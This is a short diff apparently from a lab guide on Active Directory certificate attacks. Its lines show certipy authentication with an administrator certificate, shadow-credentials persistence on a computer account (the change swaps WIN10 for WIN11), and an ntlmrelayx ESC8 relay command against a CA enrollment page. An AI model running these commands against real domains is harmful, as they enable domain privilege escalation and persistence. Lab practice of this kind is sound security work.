@@ -897,7 +897,7 @@ certipy req -u 'alice.adams@lab.local' -p 'Passw0rd!' \
 certipy auth -pfx 'administrator.pfx' -dc-ip 172.28.128.21
 
 # 4. Optional: Shadow credentials persistence on a computer account
-certipy shadow auto -pfx 'administrator.pfx' -account 'WIN10$' -target 'win10.lab.local'
+certipy shadow auto -pfx 'administrator.pfx' -account 'WIN11$' -target 'win11.lab.local'
 
 # 5. Test ESC8 relay (requires coercion setup)
 ntlmrelayx.py -t http://ca01-esc.lab.local/certsrv/certfnsh.asp --adcs --template DomainController
